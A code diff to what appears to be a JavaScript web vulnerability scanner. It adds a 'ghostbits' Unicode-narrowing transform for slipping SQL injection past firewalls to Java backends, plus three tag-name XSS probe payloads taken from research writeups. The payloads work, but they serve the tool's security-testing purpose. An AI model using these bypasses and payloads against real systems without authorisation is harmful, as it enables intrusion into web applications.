@@ -124,6 +124,18 @@ const TRANSFORMS = {
   // backends that NFKC-normalize input after filtering, reopening the
   // string → DBMS syntax error. Percent-encoded so enc() preserves it.
   uninorm: (p) => p.replace(/'/g, "%EF%BC%87").replace(/"/g, "%EF%BC%82"),
+  // community 2026-11-30: Ghost Bits / Cast Attack (Black Hat Asia 2026,
+  // Bai & Chen) — Java silently narrows a 16-bit char to an 8-bit byte,
+  // dropping the high bits: U+0127 ('ħ') rebuilds to ', U+0122 ('Ģ') to ",
+  // and U+01xx letters to their ASCII base. The WAF sees harmless Unicode
+  // while a Java backend (Tomcat/Spring/Jetty/...) reconstructs the attack
+  // bytes. encodeURIComponent emits the UTF-8 %XX form, which enc()
+  // preserves.
+  ghostbits: (p) => {
+    const ghost = (c) => String.fromCharCode(c.charCodeAt(0) + 0x100);
+    return p.replace(/['"]/g, ghost)
+            .replace(/\b(UNION|SELECT|AND|OR|FROM|WHERE|SLEEP)\b/gi, (m) => [...m].map(ghost).join(""));
+  },
 };
 
 const LEVEL_TRANSFORMS = {
@@ -131,7 +143,8 @@ const LEVEL_TRANSFORMS = {
   2: ["randomcase", "space2comment", "tabspace", "charencode"],
   3: ["randomcase", "space2comment", "tabspace", "newlinespace", "charencode",
       "doubleencode", "versioned-comments", "nullbyte", "keyword-split",
-      "jsonwrap", "xmlentities", "xmlentities-dec", "ffspace", "uninorm"],
+      "jsonwrap", "xmlentities", "xmlentities-dec", "ffspace", "uninorm",
+      "ghostbits"],
 };
 
 /* encodeURIComponent that preserves intentional %XX sequences from transforms */
@@ -244,9 +257,23 @@ const XSS_PROBES = [
   // string with no semicolon, plus, or angle brackets — bypasses filters
   // that block ; + % " < > (Root-Me DOM-XSS writeup, Nov 18 2026).
   { name: "js-minus", t: "'-{C}-'", kinds: ["js"] },
+  // --- community additions 2026-11-30 (web-indexed writeup roundup) ---
+  // Tag-name XSS, second sink: javascript: URI navigation — the canary
+  // rides in the tag name after JAVASCRIPT:, localName hands it back
+  // lowercased, and location= navigates to it (PortSwigger Research,
+  // "What's in a tag name? JavaScript, apparently", Aug 25 2026; distinct
+  // sink from the tagname-localname constructor-eval probe).
+  { name: "tagname-location", t: "<JAVASCRIPT:{C} onfocus=location=localName autofocus tabindex=1>", kinds: ["tag"] },
+  // Tag-name XSS, forgotten retrieval primitive: getAttributeNode('onfocus')
+  // instead of attributes[0] (same PortSwigger research writeup).
+  { name: "tagname-getattrnode", t: `<{C} onfocus="getAttributeNode('onfocus').value=localName,onfocus()" autofocus tabindex=1>`, kinds: ["tag"] },
+  // Tag-name XSS, eval sink via the part attribute: the part attribute
+  // turns the handler string into an array, Function/eval executes the
+  // localName portion (same PortSwigger research writeup).
+  { name: "tagname-part-eval", t: `<{C} onfocus="event=localName;part=onfocus,onfocus=Function,eval(part[1])()" tabindex=1 autofocus>`, kinds: ["tag"] },
 ];
 
-const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 44 };
+const XSS_LEVEL_CUTOFF = { 1: 16, 2: 20, 3: 47 };
 
 /* ------------------------------------------------------------------ */
 /* SSTI — distinctive-math probes (detection only)                     */
